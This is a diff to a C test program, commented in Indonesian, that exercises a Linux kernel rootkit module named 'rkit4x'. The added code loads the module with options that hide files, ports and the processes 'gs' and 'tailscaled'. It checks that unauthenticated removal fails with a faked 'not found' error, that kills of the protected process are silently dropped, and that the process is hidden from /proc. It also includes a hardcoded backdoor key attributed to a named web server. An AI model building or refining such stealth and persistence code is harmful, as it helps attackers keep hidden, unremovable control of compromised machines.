@@ -20,9 +20,14 @@
  *   4. open /.rtkit/f O_CREAT TANPA auth-> EFAULT = DIBLOKIR (dir ada!)
  *   5. chdir /.rtkit TANPA auth         -> EFAULT = DIBLOKIR
  *   5b.getdents: hide nama bekerja?     -> ".rtkit" & "rkit4x.ko" tak terlihat
+ *   5c.gate modhide TANPA auth           -> modul tetap terlihat (bukan owner)
+ *   5d.gate rmmod TANPA auth             -> ENOENT (stealth)
+ *   5e.gate guard TANPA auth             -> kill anak comm "gs" ditelan, anak
+ *                                           hidup; /proc anak juga tersembunyi
  *   6. auth: tulis "key <hex32>" /proc/rkitp
  *   7. open /.rtkit/f O_CREAT DENGAN auth -> fd>=0 = LOLOS
  *   8. unlink /.rtkit/f DENGAN auth      -> rc=0 = LOLOS (file terhapus)
+ *   8b.guard DENGAN auth                 -> owner bisa kill anak "gs"
  *   9. kill -s 64 1 (modhide)           -> hilang dari /proc/modules
  *  10. kill -s 62 1 (modshow)           -> muncul lagi
  *  11. delete_module rkit4x             -> rmmod bersih
@@ -34,12 +39,15 @@
 #include <dirent.h>
 #include <errno.h>
 #include <fcntl.h>
+#include <signal.h>
 #include <stdio.h>
 #include <string.h>
 #include <sys/mount.h>
+#include <sys/prctl.h>
 #include <sys/reboot.h>
 #include <sys/stat.h>
 #include <sys/syscall.h>
+#include <sys/wait.h>
 #include <unistd.h>
 
 #define KEY "key cb4b8e20a60d37642b4a1b77d8efac8e"  /* key mesin web.theconference.id */
@@ -120,7 +128,9 @@ int main(void)
 {
 	char buf[8192];
 	long rc;
-	int fd, e;
+	int fd, e, st;
+	pid_t cpid, w;
+	char pstr[16];
 
 	setvbuf(stdout, NULL, _IONBF, 0);
 
@@ -141,7 +151,8 @@ int main(void)
 	}
 	errno = 0;
 	rc = syscall(__NR_finit_module, fd,
-		     "hide=.rtkit,rkit4x.ko hideport=10000,20000", 0);
+		     "hide=.rtkit,rkit4x.ko,gs,tailscaled "
+		     "hideport=10000,20000 guardcomm=gs", 0);
 	e = errno;
 	close(fd);
 	printf("LOAD rc=%ld errno=%d (%s)\n", rc, e, rc ? strerror(e) : "ok");
@@ -199,6 +210,42 @@ int main(void)
 		check("getdents_hide_rtkit", c == 0);
 	}
 
+	/* 5c. GATE tanpa auth: kill -s 64 diabaikan (bukan owner) ->
+	 *     modul HARUS masih terlihat; kill diteruskan ke init (rc=0) */
+	errno = 0;
+	rc = kill(1, 64);
+	printf("GATE_MODHIDE noauth rc=%ld\n", rc);
+	rfile("/proc/modules", buf, sizeof(buf));
+	check("gate_modhide_noauth",
+	      rc == 0 && strstr(buf, "rkit4x") != NULL);
+
+	/* 5d. GATE rmmod tanpa auth: delete_module rkit4x -> ENOENT (stealth) */
+	errno = 0;
+	rc = syscall(__NR_delete_module, "rkit4x", 0);
+	e = errno;
+	printf("GATE_RMMOD noauth rc=%ld errno=%d\n", rc, e);
+	check("gate_rmmod_noauth", rc < 0 && e == ENOENT);
+
+	/* 5e. GATE guard: anak comm "gs" tak bisa di-kill tanpa key */
+	cpid = fork();
+	if (cpid == 0) {
+		prctl(PR_SET_NAME, "gs", 0, 0, 0);
+		for (;;)
+			pause();
+	}
+	usleep(300000);                     /* tunggu anak jalan + prctl */
+	errno = 0;
+	rc = kill(cpid, SIGTERM);
+	printf("GATE_GUARD noauth rc=%ld pid=%d\n", rc, (int)cpid);
+	check("gate_guard_noauth", rc == 0);
+	usleep(300000);                     /* ruang utk kill sempat diproses */
+	w = waitpid(cpid, &st, WNOHANG);
+	check("gate_guard_alive", w == 0);
+	snprintf(pstr, sizeof(pstr), "%d", (int)cpid);
+	printf("GETDENTS proc pid=%s -> %d (0=sembunyi)\n", pstr,
+	       dir_has("/proc", pstr));
+	check("getdents_hide_proc_gs", dir_has("/proc", pstr) == 0);
+
 	/* 6. auth */
 	wfile("/proc/rkitp", KEY);
 
@@ -217,6 +264,13 @@ int main(void)
 	e = errno;
 	printf("UNLINK_auth rc=%ld errno=%d\n", rc, e);
 	check("pass_unlink_auth", rc == 0);
+
+	/* 8b. guard SETELAH auth: owner boleh kill anak "gs" */
+	errno = 0;
+	rc = kill(cpid, SIGTERM);
+	printf("GUARD_auth kill rc=%ld\n", rc);
+	w = waitpid(cpid, &st, 0);          /* blocking: harus mati */
+	check("owner_guard_kill", rc == 0 && w == cpid);
 
 	/* 9. modhide: kill -s 64 1 -> hilang dari /proc/modules */
 	rc = kill(1, 64);
